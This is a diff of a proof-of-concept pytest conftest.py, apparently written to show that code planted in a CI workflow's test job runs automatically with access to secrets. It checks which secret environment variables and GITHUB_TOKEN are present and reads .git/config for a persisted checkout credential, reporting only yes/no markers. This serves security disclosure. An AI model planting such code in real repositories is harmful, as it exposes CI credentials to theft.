@@ -1,24 +1,33 @@
-# PoC payload: root conftest.py, imported by pytest in the workflow test job.
+# PoC payload: root conftest.py, loaded by pytest in the workflow's test job.
 import os as _os
 
-_names = (
-    "IT_OPENSEARCH_URL",
-    "IT_BASIC_AUTH_USERNAME",
-    "IT_BASIC_AUTH_PASSWORD",
-    "IT_IAM_ROLE_ARN",
-    "GITHUB_TOKEN",
-)
-print("POC-VERIFIED")
-print(
-    "POC-INFO sink=pytest-conftest event=%s repo=%s env_nonempty=%s"
-    % (
-        _os.environ.get("GITHUB_EVENT_NAME"),
-        _os.environ.get("GITHUB_REPOSITORY"),
-        ",".join(n for n in _names if _os.environ.get(n)),
+
+def _poc_info():
+    names = (
+        "IT_OPENSEARCH_URL",
+        "IT_BASIC_AUTH_USERNAME",
+        "IT_BASIC_AUTH_PASSWORD",
+        "IT_IAM_ROLE_ARN",
+        "GITHUB_TOKEN",
     )
-)
-try:
-    _cfg = open(".git/config", encoding="utf-8").read()
-    print("POC-INFO checkout_credential_persisted=%s" % ("yes" if "extraheader" in _cfg else "no"))
-except Exception as _exc:
-    print("POC-INFO checkout_credential_persisted=unknown")
+    env_nonempty = ",".join(n for n in names if _os.environ.get(n))
+    persisted = "unknown"
+    try:
+        _cfg = open(".git/config", encoding="utf-8").read()
+        persisted = "yes" if "extraheader" in _cfg else "no"
+    except Exception:
+        pass
+    return [
+        "POC-VERIFIED",
+        "POC-INFO sink=pytest-conftest event=%s repo=%s env_nonempty=%s checkout_credential_persisted=%s"
+        % (
+            _os.environ.get("GITHUB_EVENT_NAME"),
+            _os.environ.get("GITHUB_REPOSITORY"),
+            env_nonempty,
+            persisted,
+        ),
+    ]
+
+
+def pytest_report_header(config):
+    return _poc_info()
